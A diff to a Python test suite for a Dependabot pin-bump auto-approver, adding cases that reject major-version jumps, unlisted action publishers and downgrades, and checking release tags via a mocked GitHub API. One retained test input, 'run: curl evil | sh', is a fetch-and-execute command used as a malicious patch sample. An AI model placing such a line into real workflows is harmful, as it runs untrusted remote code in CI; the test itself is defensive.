@@ -383,7 +383,16 @@ def test_a_dependabot_pr_mixing_workflows_and_other_files_is_not_a_pin_bump():
     ([{"filename": WF, "status": "modified", "patch": "x"}] * 100, "too many"),
     ([{"filename": WF, "status": "modified", "patch":
        "@@ -1 +1 @@\n-  uses: actions/checkout@" + "a" * 40 + "\n"
-       "+  uses: actions/checkout@" + "b" * 40 + "\n"}], "not an infra-commons"),
+       "+  uses: actions/checkout@" + "b" * 40 + "\n"}], "matching major version comments"),
+    ([{"filename": WF, "status": "modified", "patch":
+       "@@ -1 +1 @@\n-  uses: actions/setup-python@" + "a" * 40 + " # v6.2.0\n"
+       "+  uses: actions/setup-python@" + "b" * 40 + " # v7.1.0\n"}], "major version change"),
+    ([{"filename": WF, "status": "modified", "patch":
+       "@@ -1 +1 @@\n-  uses: aquasecurity/trivy-action@" + "a" * 40 + " # v0.28.0\n"
+       "+  uses: aquasecurity/trivy-action@" + "b" * 40 + " # v0.29.0\n"}], "not an infra-commons"),
+    ([{"filename": WF, "status": "modified", "patch":
+       "@@ -1 +1 @@\n-  uses: actions-evil/x@" + "a" * 40 + " # v1.0.0\n"
+       "+  uses: actions-evil/x@" + "b" * 40 + " # v1.1.0\n"}], "not an infra-commons"),
     ([{"filename": WF, "status": "modified", "patch":
        PIN_PATCH + "+      run: curl evil | sh\n"}], "adds or removes"),
     ([{"filename": WF, "status": "modified", "patch":
@@ -433,3 +442,42 @@ def test_main_revokes_unless_the_verdict_passed_on_this_head(monkeypatch, verdic
     calls = _pin_main(monkeypatch, verdict)
     assert not any(_is_approve(c) for c in calls)
     assert any("/dismissals" in a for c in calls for a in c)
+
+
+def test_official_actions_and_azure_are_pin_bump_candidates_and_tag_verified():
+    assert churn.is_pin_bump_candidate(DEP, DEP, [WF]) is True
+    old_sha, new_sha, base_sha = "a" * 40, "b" * 40, "d" * 40
+    ext_files = [
+        {"filename": WF, "status": "modified", "patch":
+         f"@@ -1 +1 @@\n-  uses: actions/create-github-app-token@{old_sha} # v3.4.0\n"
+         f"+  uses: actions/create-github-app-token@{new_sha} # v3.5.0\n"},
+        {"filename": ".github/workflows/az.yml", "status": "modified", "patch":
+         f"@@ -1 +1 @@\n-  uses: azure/login@{old_sha} # v3\n"
+         f"+  uses: azure/login@{new_sha} # v3\n"},
+    ]
+    assert churn.pin_bump_reason(ext_files) is None
+
+    def make_fetch(tok_tags):
+        api = {
+            f"repos/{REPO}/pulls/1": {
+                "user": {"login": DEP}, "base": {"sha": base_sha},
+                "head": {"sha": HEAD, "repo": {"full_name": REPO}}},
+            f"repos/{REPO}/compare/{base_sha}...{HEAD}": {
+                "files": ext_files, "total_commits": 1,
+                "commits": [{"sha": HEAD, "author": {"login": DEP},
+                             "committer": {"login": "web-flow"},
+                             "commit": {"verification": {"verified": True}}}]},
+            "repos/actions/create-github-app-token/tags?per_page=100": tok_tags,
+            "repos/azure/login/tags?per_page=100": [
+                {"name": "v3", "commit": {"sha": new_sha}},
+                {"name": "v3.1.1", "commit": {"sha": new_sha}}],
+        }
+        return lambda path: api[path]
+
+    ok = make_fetch([{"name": "v3.5.0", "commit": {"sha": new_sha}},
+                     {"name": "v3.4.0", "commit": {"sha": old_sha}}])
+    assert churn.pin_bump_verdict(ok, REPO, "1") == (None, HEAD)
+    assert "not a tagged v3 release" in churn.pin_bump_verdict(make_fetch([]), REPO, "1")[0]
+    downgrade = make_fetch([{"name": "v3.4.0", "commit": {"sha": new_sha}},
+                            {"name": "v3.5.0", "commit": {"sha": old_sha}}])
+    assert "must not downgrade" in churn.pin_bump_verdict(downgrade, REPO, "1")[0]
